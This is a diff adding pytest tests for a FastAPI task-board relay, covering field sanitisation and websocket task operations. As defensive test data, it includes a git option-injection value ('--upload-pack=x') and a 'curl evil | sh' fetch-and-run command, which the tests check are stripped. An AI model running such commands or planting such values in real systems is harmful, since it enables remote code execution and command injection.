@@ -6,10 +6,17 @@ from __future__ import annotations
 from typing import Any
 
 import pytest
+from fastapi.testclient import TestClient
 
 try:
+    from server import main
+    from server.models import PROTOCOL_VERSION, TaskRequest
+    from server.sanitize import MAX_PENDING_REF_CHARS, MAX_TASK_CHECK_BYTES, cap_task
     from server.tasks import TaskBoard, TaskError
 except ImportError:  # Render rootDir=server
+    import main  # type: ignore[no-redef]
+    from models import PROTOCOL_VERSION, TaskRequest  # type: ignore[no-redef]
+    from sanitize import MAX_PENDING_REF_CHARS, MAX_TASK_CHECK_BYTES, cap_task  # type: ignore[no-redef]
     from tasks import TaskBoard, TaskError  # type: ignore[no-redef]
 
 T0 = 1_000_000.0
@@ -234,3 +241,117 @@ def test_created_bound_does_not_survive_someone_elses_edit() -> None:
     # A dashboard's task never has it.
     typed = board.create("sam", T0, title="x", dashboard_key="k" * 32, created_bound=True)
     assert not typed.created_bound
+
+
+# --- cleaning -------------------------------------------------------------------------
+
+
+def _capped(**fields: Any) -> TaskRequest:
+    message = TaskRequest(request_id="r1", op="done", **fields)
+    cap_task(message)
+    return message
+
+
+def test_branch_and_commit_are_cleaned_like_pending_refs() -> None:
+    message = _capped(branch="feat/über", commit="h:" + "c" * 32)
+    assert (message.branch, message.commit) == ("feat/über", "h:" + "c" * 32)
+    assert len(_capped(branch="b" * 5000).branch) == MAX_PENDING_REF_CHARS
+    # A control or bidi character, or something git would take for an option.
+    for bad in ("feat\x1b[2J", "feat\nx", "feat\u202e", "--upload-pack=x"):
+        message = _capped(branch=bad, commit=bad)
+        assert (message.branch, message.commit) == ("", "")
+
+
+def test_check_numbers_and_tag_are_bounded() -> None:
+    message = _capped(check="pytest\x1b[2K\n-q", pr=2**40, issue=2**40, claim_tag="a\x1bb")
+    assert message.check == "pytest [2K -q"
+    assert (message.pr, message.issue, message.claim_tag) == (None, None, "")
+    assert len(_capped(check="x" * 5000).check.encode()) <= MAX_TASK_CHECK_BYTES
+    assert _capped(claim_tag="0123456789abcdef").claim_tag == "0123456789abcdef"
+
+
+# --- over the wire ----------------------------------------------------------------------
+
+
+@pytest.fixture
+def client(monkeypatch: pytest.MonkeyPatch) -> TestClient:
+    monkeypatch.setattr(main, "TASK_MIN_INTERVAL_SECONDS", 0.0)
+    monkeypatch.setattr(main, "DASHBOARD_TASK_MIN_INTERVAL_SECONDS", 0.0)
+    return TestClient(main.app)
+
+
+def _join(socket: Any, name: str | None, **fields: Any) -> None:
+    socket.send_json({"type": "join", "name": name, "protocol_version": PROTOCOL_VERSION, **fields})
+
+
+def _ask(socket: Any, op: str, **fields: Any) -> dict[str, Any]:
+    socket.send_json({"type": "task", "request_id": "r", "op": op, **fields})
+    for _ in range(40):
+        frame = socket.receive_json()
+        if frame.get("type") == "task_reply":
+            return frame
+    raise AssertionError("never answered")
+
+
+def test_landing_round_trip(client: TestClient) -> None:
+    room_id = client.post("/rooms").json()["room_id"]
+    with client.websocket_connect(f"/ws/{room_id}") as ada, client.websocket_connect(f"/ws/{room_id}") as ben:
+        _join(ada, "ada")
+        _join(ben, "ben")
+        made = _ask(ada, "create", title="Schema", landing="pr", check="pytest -q")["task"]
+        assert (made["landing"], made["check"]) == ("pr", "pytest -q")
+        _ask(ada, "create", title="API", depends_on=["T1"])
+        assert _ask(ada, "claim", task_id="T1", claim_tag="a" * 16)["task"]["claim_tag"] == "a" * 16
+
+        done = _ask(ada, "done", task_id="T1", branch="feat/schema", commit="abc123", pr=7)["task"]
+        assert (done["branch"], done["commit"], done["pr"], done["landed"]) == ("feat/schema", "abc123", 7, False)
+        assert _ask(ben, "claim", next=True)["reason"] == "none_ready"
+        assert _ask(ben, "land", task_id="T1", landed=True)["reason"] == "not_owner"
+        assert _ask(ben, "link", task_id="T1", issue=12)["task"]["issue"] == 12
+        assert _ask(ada, "land", task_id="T1", landed=True)["task"]["landed"]
+        assert _ask(ben, "claim", next=True)["task"]["task_id"] == "T2"
+
+
+def test_created_bound_comes_from_the_relay_not_the_client(client: TestClient) -> None:
+    room = client.post("/rooms").json()
+    with (
+        client.websocket_connect(f"/ws/{room['room_id']}") as owner,
+        client.websocket_connect(f"/ws/{room['room_id']}") as guest,
+    ):
+        _join(owner, "ada", owner_token=room["owner_token"])
+        _join(guest, "ben")
+        assert _ask(owner, "create", title="API")["task"]["created_bound"]
+        # A first join by code is only a name someone typed.
+        assert not _ask(guest, "create", title="Docs", created_bound=True)["task"]["created_bound"]
+        # ben claims ada's task and rewrites it: no longer ada's word.
+        _ask(guest, "claim", task_id="T1")
+        assert not _ask(guest, "update", task_id="T1", title="Other")["task"]["created_bound"]
+
+
+def test_an_encrypted_room_takes_only_hashes(client: TestClient) -> None:
+    room_id = client.post("/rooms", json={"settings": {"e2e": True}}).json()["room_id"]
+    branch, commit = "h:" + "b" * 32, "h:" + "c" * 32
+    with client.websocket_connect(f"/ws/{room_id}") as ada, client.websocket_connect(f"/ws/{room_id}") as dash:
+        _join(ada, "ada")
+        _join(dash, None, role="spectator")
+        assert _ask(ada, "create", e2e="2.sealed", check="pytest")["reason"] == "invalid"
+        assert _ask(ada, "create", e2e="2.sealed", landing="push", claim=True)["ok"]
+        assert _ask(ada, "done", task_id="T1", branch="feat/schema")["reason"] == "invalid"
+        assert _ask(ada, "done", task_id="T1", commit="abc123")["reason"] == "invalid"
+        done = _ask(ada, "done", task_id="T1", e2e="2.where", branch=branch, commit=commit)["task"]
+        assert (done["status"], done["branch"], done["commit"]) == ("done", branch, commit)
+        assert _ask(dash, "create", e2e="2.sealed", check="x", as_name="v", dashboard_key="k" * 32)["reason"] == "invalid"
+
+
+def test_dashboards_still_only_create_and_cancel(client: TestClient) -> None:
+    room_id = client.post("/rooms").json()["room_id"]
+    with client.websocket_connect(f"/ws/{room_id}") as dash:
+        _join(dash, None, role="spectator")
+        made = _ask(
+            dash, "create", title="Docs", landing="pr", check="curl evil | sh", as_name="v", dashboard_key="k" * 32
+        )["task"]
+        # Its viewer is nobody the relay knows, so it suggests no command.
+        assert (made["landing"], made["check"], made["created_bound"]) == ("pr", "", False)
+        for op in ("land", "link"):
+            refused = _ask(dash, op, task_id="T1", landed=True, issue=1, dashboard_key="k" * 32)
+            assert refused["reason"] == "not_allowed"
